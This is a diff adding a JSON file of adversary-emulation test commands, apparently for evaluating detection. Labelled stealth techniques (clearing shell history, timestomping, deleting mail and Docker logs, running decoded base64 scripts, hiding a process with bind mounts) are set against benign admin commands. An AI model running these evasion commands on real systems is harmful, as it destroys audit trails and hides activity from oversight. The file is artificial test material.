+   }
+  },
+  {
+   "ability_id": "3a39bf7d2f51a48b68241bcfaaa0ac6a",
+   "name": "Binary simply packed by UPX (linux)",
+   "technique_id": "T1027.002",
+   "technique_name": "Obfuscated Files or Information: Software Packing",
+   "command": "cp c92729_test_upx /tmp/packed_bin && /tmp/packed_bin",
+   "tactics": [
+    "stealth"
+   ],
+   "weight": 0.0,
+   "observed": {
+    "ok": 0,
+    "failed": 2,
+    "ran_invisible": 1
+   }
+  },
+  {
+   "ability_id": "006930293276242ef8e47b1f3d682d94",
+   "name": "Space After Filename",
+   "technique_id": "T1036.006",
+   "technique_name": "Masquerading: Space after Filename",
+   "command": "mkdir -p /tmp/atomic-test-T1036.006; cd /tmp/atomic-test-T1036.006; mkdir -p 'testdirwithspaceend '; [ \"$(uname)\" = 'FreeBSD' ] && /bin/echo \"#\\!/bin/sh\" > \"testdirwithspaceend /init \" && echo 'echo \"print(\\\"running T1035.006 with space after filename to masquerade init\\\")\" | python3.9' >> \"testdirwithspaceend /init \" && echo \"exit\" >> \"testdirwithspaceend /init \" || /usr/bin/echo -e \"%d\\na\\n#!/usr/bin/perl\\nprint \\\"running T1035.006 with space after filename to masquerade init\\\\n\\\";\\nqx/cp \\/usr\\/bin\\/perl 'init  '/;\\nqx/'.\\/init  ' -e 'sleep 5'/;\\n.\\nwq\\n\" | ed 'testdirwithspaceend /init ' >/dev/null; chmod +x 'testdirwithspaceend /init '; './testdirwithspaceend /init '",
+   "tactics": [
+    "stealth"
+   ],
+   "weight": 0.0,
+   "observed": {
+    "ok": 0,
+    "failed": 2,
+    "ran_invisible": 2
+   }
+  },
+  {
+   "ability_id": "6004a80b66c4c3e30595f178d91e2051",
+   "name": "Hex decoding with shell utilities",
+   "technique_id": "T1140",
+   "technique_name": "Deobfuscate/Decode Files or Information",
+   "command": "ENCODED=$(echo 'Hello from Atomic Red Team test T1140!' | xxd -ps -c 256); printf $ENCODED | xxd -r -p; echo $ENCODED | xxd -r -p; echo $(echo $ENCODED) | xxd -r -p; echo $ENCODED > /tmp/T1140.encoded && xxd -r -p /tmp/T1140.encoded; echo $ENCODED > /tmp/T1140.encoded && xxd -r -p < /tmp/T1140.encoded; echo $ENCODED > /tmp/T1140.encoded && cat /tmp/T1140.encoded | xxd -r -p; echo $ENCODED > /tmp/T1140.encoded && cat < /tmp/T1140.encoded | xxd -r -p",
+   "tactics": [
+    "stealth"
+   ],
+   "weight": 0.0,
+   "observed": {
+    "ok": 0,
+    "failed": 2,
+    "ran_invisible": 2
+   }
+  },
+  {
+   "ability_id": "80be956df11e4a384333150807c3ccd9",
+   "name": "Decode base64 Data into Script",
+   "technique_id": "T1027",
+   "technique_name": "Obfuscated Files or Information",
+   "command": "if [ \"$(uname)\" = 'FreeBSD' ]; then cmd=\"b64decode -r\"; else cmd=\"base64 -d\"; fi;; cat /tmp/encoded.dat | $cmd > /tmp/art.sh; chmod +x /tmp/art.sh; /tmp/art.sh",
+   "tactics": [
+    "stealth"
+   ],
+   "weight": 0.0,
+   "observed": {
+    "ok": 0,
+    "failed": 2,
+    "ran_invisible": 2
+   }
+  },
+  {
+   "ability_id": "dd2031cb809d52334e1d19bdb7778977",
+   "name": "Clear Bash history (ln dev/null)",
+   "technique_id": "T1070.003",
+   "technique_name": "Indicator Removal: Clear Command History",
+   "command": "ln -sf /dev/null ~/.bash_history",
+   "tactics": [
+    "stealth"
+   ],
+   "weight": 1.0,
+   "observed": {
+    "ok": 2,
+    "failed": 0,
+    "ran_invisible": 0
+   }
+  },
+  {
+   "ability_id": "6efe9aca2e26bf85807bd3e22619055d",
+   "name": "Copy and Delete Mailbox Data on Linux",
+   "technique_id": "T1070.008",
+   "technique_name": "Indicator Removal: Clear Mailbox Data",
+   "command": "mkdir -p /var/spool/mail/copy && for file in /var/spool/mail/*; do if [ \"$(basename \"$file\")\" != \"copy\" ]; then cp -R \"$file\" /var/spool/mail/copy/; fi; done && rm -rf /var/spool/mail/copy/*",
+   "tactics": [
+    "stealth"
+   ],
+   "weight": 1.0,
+   "observed": {
+    "ok": 1,
+    "failed": 0,
+    "ran_invisible": 1
+   }
+  },
+  {
+   "ability_id": "1c604e4a59f16e838bc184792fcd59ba",
+   "name": "Clear Bash history (echo)",
+   "technique_id": "T1070.003",
+   "technique_name": "Indicator Removal: Clear Command History",
+   "command": "echo \"\" > ~/.bash_history",
+   "tactics": [
+    "stealth"
+   ],
+   "weight": 1.0
+  },
+  {
+   "ability_id": "baf1e1af5a9a7fdfe4cfc5d111a25174",
+   "name": "Modify file timestamps using reference file",
+   "technique_id": "T1070.006",
+   "technique_name": "Indicator Removal: Timestomp",
+   "command": "touch /tmp/T1070.006-reference.txt; touch -acmr /bin/sh /tmp/T1070.006-reference.txt",
+   "tactics": [
+    "stealth"
+   ],
+   "weight": 1.0,
+   "observed": {
+    "ok": 2,
+    "failed": 0,
+    "ran_invisible": 2
+   }
+  },
+  {
+   "ability_id": "23d7e527e935b4c35b7a2a27d4f66005",
+   "name": "Clear Bash history (rm)",
+   "technique_id": "T1070.003",
+   "technique_name": "Indicator Removal: Clear Command History",
+   "command": "rm ~/.bash_history",
+   "tactics": [
+    "stealth"
+   ],
+   "weight": 1.0,
+   "observed": {
+    "ok": 1,
+    "failed": 0,
+    "ran_invisible": 1
+   }
+  },
+  {
+   "ability_id": "fabecd2012d661ede81ad5d912115766",
+   "name": "Overwrite and delete a file with shred",
+   "technique_id": "T1070.004",
+   "technique_name": "Indicator Removal: File Deletion",
+   "command": "shred -u /tmp/victim-shred.txt",
+   "tactics": [
+    "stealth"
+   ],
+   "weight": 0.0,
+   "observed": {
+    "ok": 0,
+    "failed": 2,
+    "ran_invisible": 2
+   }
+  },
+  {
+   "ability_id": "d1c224a9d62c9abc70e680abd4b32986",
+   "name": "Hiding a malicious process with bind mounts",
+   "technique_id": "T1036.004",
+   "technique_name": "Masquerading: Masquerade Task or Service",
+   "command": "eval '(while true; do :; done) &'; echo $! > /tmp/evil_pid.txt; random_kernel_pid=$(ps -ef | grep \"\\[.*\\]\" | awk '{print $2}' | shuf -n 1); sudo mount -B /proc/$random_kernel_pid /proc/$(cat /tmp/evil_pid.txt)",
+   "tactics": [
+    "stealth"
+   ],
+   "weight": 0.0,
+   "observed": {
+    "ok": 0,
+    "failed": 3,
+    "ran_invisible": 0
+   }
+  },
+  {
+   "ability_id": "541ae50dab880a665b83c2234a40c0a8",
+   "name": "Clear Docker Container Logs",
+   "technique_id": "T1070.003",
+   "technique_name": "Indicator Removal: Clear Command History",
+   "command": "docker container prune -f && sudo truncate -s 0 /var/lib/docker/containers/*/*-json.log",
+   "tactics": [
+    "stealth"
+   ],
+   "weight": 1.0,
+   "observed": {
+    "ok": 0,
+    "failed": 1,
+    "ran_invisible": 1
+   }
+  },
+  {
+   "ability_id": "c9c5e0ffc0a02e309f7bdf4e2a3e5a65",
+   "name": "Clear history of a bunch of shells",
+   "technique_id": "T1070.003",
+   "technique_name": "Indicator Removal: Clear Command History",
+   "command": "unset HISTFILE; export HISTFILESIZE=0; history -c",
+   "tactics": [
+    "stealth"
+   ],
+   "weight": 1.0,
+   "observed": {
+    "ok": 0,
+    "failed": 1,
+    "ran_invisible": 1
+   }
+  }
+ ],
+ "benign": [
+  {
+   "ability_id": "5b0f6a10-0c1e-4b6e-9a01-0000000b0001",
+   "name": "Create deploy service account",
+   "technique_id": "BENIGN-USER",
+   "technique_name": "Admin account management",
+   "command": "useradd -m -s /bin/bash -c \"Deploy user\" deploy",
+   "tactics": [
+    "benign"
+   ]
+  },
+  {
+   "ability_id": "5b0f6a10-0c1e-4b6e-9a01-0000000b0002",
+   "name": "Create CI service account",
+   "technique_id": "BENIGN-USER",
+   "technique_name": "Admin account management",
+   "command": "useradd -m -s /bin/bash -c \"Jenkins CI\" jenkins",
+   "tactics": [
+    "benign"
+   ]
+  },
+  {
+   "ability_id": "5b0f6a10-0c1e-4b6e-9a01-0000000b0003",
+   "name": "Add ops team SSH key",
+   "technique_id": "BENIGN-SSHKEY",
+   "technique_name": "Admin key management",
+   "command": "mkdir -p /root/.ssh && echo \"ssh-ed25519 AAAAC3NzaC1lZDI1NTE5AAAAIOpsBastionKeyForTrainingOnly0000000000000000 ops@bastion-01\" >> /root/.ssh/authorized_keys && chmod 600 /root/.ssh/authorized_keys",
+   "tactics": [
+    "benign"
+   ]
+  },
+  {
+   "ability_id": "5b0f6a10-0c1e-4b6e-9a01-0000000b0004",
+   "name": "Nightly logrotate cron",
+   "technique_id": "BENIGN-CRON",
+   "technique_name": "Admin scheduled maintenance",
+   "command": "mkdir -p /etc/cron.d && echo \"0 3 * * * root /usr/sbin/logrotate /etc/logrotate.conf\" > /etc/cron.d/logrotate-nightly",
+   "tactics": [
+    "benign"
+   ]
+  },
+  {
+   "ability_id": "5b0f6a10-0c1e-4b6e-9a01-0000000b0005",
+   "name": "Nightly config backup cron",
+   "technique_id": "BENIGN-CRON",
+   "technique_name": "Admin scheduled maintenance",
+   "command": "mkdir -p /var/backups && (crontab -l 2>/dev/null; echo \"30 2 * * * tar czf /var/backups/etc-backup.tgz /etc\") | crontab -",
+   "tactics": [
+    "benign"
+   ]
+  },
+  {
+   "ability_id": "5b0f6a10-0c1e-4b6e-9a01-0000000b0006",
+   "name": "Start application web server",
+   "technique_id": "BENIGN-SERVICE",
+   "technique_name": "Admin service management",
+   "command": "mkdir -p /srv/app && echo ok > /srv/app/health && cd /srv/app && nohup python3 -m http.server 8080 > /var/log/app.log 2>&1 &",
+   "tactics": [
+    "benign"
+   ]
+  },
+  {
+   "ability_id": "5b0f6a10-0c1e-4b6e-9a01-0000000b0007",
+   "name": "Install application systemd unit",
+   "technique_id": "BENIGN-SERVICE",
+   "technique_name": "Admin service management",
+   "command": "mkdir -p /etc/systemd/system && printf '[Unit]\\nDescription=Internal app\\nAfter=network.target\\n\\n[Service]\\nUser=deploy\\nWorkingDirectory=/srv/app\\nExecStart=/usr/bin/python3 -m http.server 8080\\nRestart=on-failure\\n\\n[Install]\\nWantedBy=multi-user.target\\n' > /etc/systemd/system/app.service",
+   "tactics": [
+    "benign"
+   ]
+  },
+  {
+   "ability_id": "5b0f6a10-0c1e-4b6e-9a01-0000000b0008",
+   "name": "Set corporate proxy in profile",
+   "technique_id": "BENIGN-PROFILE",
+   "technique_name": "Admin environment configuration",
+   "command": "mkdir -p /etc/profile.d && printf 'export http_proxy=http://proxy.corp.internal:3128\\nexport https_proxy=http://proxy.corp.internal:3128\\nexport no_proxy=localhost,127.0.0.1,.corp.internal\\n' > /etc/profile.d/proxy.sh",
+   "tactics": [
+    "benign"
+   ]
+  },
+  {
+   "ability_id": "5b0f6a10-0c1e-4b6e-9a01-0000000b0009",
+   "name": "Scoped sudo rule for deploy",
+   "technique_id": "BENIGN-SUDO",
+   "technique_name": "Admin privilege delegation",
+   "command": "mkdir -p /etc/sudoers.d && echo \"deploy ALL=(root) NOPASSWD: /usr/bin/systemctl restart app\" > /etc/sudoers.d/deploy && chmod 440 /etc/sudoers.d/deploy",
+   "tactics": [
+    "benign"
+   ]
+  },
+  {
+   "ability_id": "5b0f6a10-0c1e-4b6e-9a01-0000000b0010",
+   "name": "Routine troubleshooting commands",
+   "technique_id": "BENIGN-SHELL",
+   "technique_name": "Admin interactive session",
+   "command": "printf 'df -h\\nfree -m\\nuptime\\ntail -n 50 /var/log/app.log\\nps aux --sort=-%%cpu | head\\nss -tlnp\\n' >> /root/.bash_history",
+   "tactics": [
+    "benign"
+   ]
+  },
+  {
+   "ability_id": "5b0f6a10-0c1e-4b6e-9a01-0000000b0011",
+   "name": "Heartbeat worker loop",
+   "technique_id": "BENIGN-SERVICE",
+   "technique_name": "Admin service management",
+   "command": "nohup sh -c 'while true; do date >> /var/log/heartbeat.log; sleep 30; done' > /dev/null 2>&1 &",
+   "tactics": [
+    "benign"
+   ]
+  },
+  {
+   "ability_id": "5b0f6a10-0c1e-4b6e-9a01-0000000b0012",
+   "name": "Install disk check helper",
+   "technique_id": "BENIGN-TOOL",
+   "technique_name": "Admin tool installation",
+   "command": "printf '#!/bin/sh\\ndf -h | awk \"\\\\$5+0 > 90 {print \\\\\"disk nearly full:\\\\\", \\\\$6}\"\\n' > /usr/local/bin/diskcheck && chmod 755 /usr/local/bin/diskcheck",
+   "tactics": [
+    "benign"
+   ]
+  },
+  {
+   "ability_id": "5b0f6a10-0c1e-4b6e-9a01-0000000b0013",
+   "name": "Stage vendor installer in /tmp",
+   "technique_id": "BENIGN-TOOL",
+   "technique_name": "Admin tool installation",
+   "command": "printf '#!/bin/sh\\necho \"Installing monitoring agent 4.2.1\"\\nmkdir -p /opt/monagent\\n' > /tmp/monagent-install.sh && chmod +x /tmp/monagent-install.sh && /tmp/monagent-install.sh",
+   "tactics": [
+    "benign"
+   ]
+  },
+  {
+   "ability_id": "5b0f6a10-0c1e-4b6e-9a01-0000000b0014",
+   "name": "Admin SSH session to localhost",
+   "technique_id": "BENIGN-SSHKEY",
+   "technique_name": "Admin key management",
+   "command": "mkdir -p /root/.ssh && ssh-keygen -q -t ed25519 -N \"\" -C \"admin@$(hostname)\" -f /root/.ssh/id_admin && cat /root/.ssh/id_admin.pub >> /root/.ssh/authorized_keys && ssh -i /root/.ssh/id_admin -o StrictHostKeyChecking=no -o BatchMode=yes root@127.0.0.1 uptime",
+   "tactics": [
+    "benign"
+   ]
+  },
+  {
+   "ability_id": "5b0f6a10-0c1e-4b6e-9a01-0000000b0015",
+   "name": "Rotate application logs by hand",
+   "technique_id": "BENIGN-SHELL",
+   "technique_name": "Admin interactive session",
+   "command": "mkdir -p /var/log/app-archive && touch /var/log/app.log && tar czf /var/log/app-archive/app-$(date +%Y%m%d%H%M).tgz /var/log/app.log && : > /var/log/app.log",
+   "tactics": [
+    "benign"
+   ]
+  },
+  {
+   "ability_id": "5b0f6a10-0c1e-4b6e-9a01-0000000b0016",
+   "name": "Add login banner",
+   "technique_id": "BENIGN-PROFILE",
+   "technique_name": "Admin environment configuration",
+   "command": "mkdir -p /etc/profile.d && printf 'echo \"Authorised use only. Activity is monitored.\"\\n' > /etc/profile.d/00-banner.sh",
+   "tactics": [
+    "benign"
+   ]
+  }
+ ]
+}
